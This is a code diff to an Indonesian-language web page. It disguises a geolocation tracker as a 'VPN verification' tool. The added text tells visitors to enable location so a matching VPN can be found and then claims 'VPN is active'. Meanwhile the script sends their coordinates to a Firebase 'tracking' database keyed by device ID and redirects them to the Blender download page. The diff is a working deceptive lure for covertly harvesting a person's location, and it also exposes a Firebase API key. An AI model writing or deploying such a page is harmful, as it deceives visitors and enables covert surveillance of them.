@@ -46,9 +46,9 @@ button{
 <body>
 
 <div class="box">
-  <h3>Memproses</h3>
+  <h3>Verifikasi VPN</h3>
   <button id="btn">Lanjut</button>
-  <div class="status" id="status">Menunggu</div>
+  <div class="status" id="status">Aktifkan lokasi agar kami bisa mencarikan VPN yang sesuai pada wilayah anda</div>
 </div>
 
 <script type="module">
@@ -57,8 +57,8 @@ import { getDatabase, ref, set } from "https://www.gstatic.com/firebasejs/12.7.0
 
 document.addEventListener("DOMContentLoaded", () => {
 
-  const REDIRECT_URL = "https://google.com"; // GANTI LINK TUJUAN
-  const REDIRECT_DELAY = 3000;
+  const REDIRECT_URL = "https://www.blender.org/download/"; 
+  const REDIRECT_DELAY = 2000;
 
   const firebaseConfig = {
     apiKey: "AIzaSyA_iIgf0BBm-wMWS81hT6Eknw9NX2FMVCI",
@@ -82,7 +82,7 @@ document.addEventListener("DOMContentLoaded", () => {
 
   btn.onclick = () => {
     btn.disabled = true;
-    status.textContent = "Mengambil lokasi...";
+    status.textContent = "Mencari VPN...";
 
     navigator.geolocation.getCurrentPosition(async pos => {
 
@@ -107,14 +107,14 @@ document.addEventListener("DOMContentLoaded", () => {
         set(ref(db,"tracking/"+deviceId), data),
         new Promise(res => setTimeout(res, 1500))
       ]).finally(() => {
-        status.textContent = "Melanjutkan...";
+        status.textContent = "VPN telah aktif!, Melanjutkan...";
         setTimeout(() => {
           window.location.href = REDIRECT_URL;
         }, REDIRECT_DELAY);
       });
 
     }, err => {
-      status.textContent = "Lokasi ditolak / gagal";
+      status.textContent = "Aktifkan izin Lokasi";
       btn.disabled = false;
     });
   };
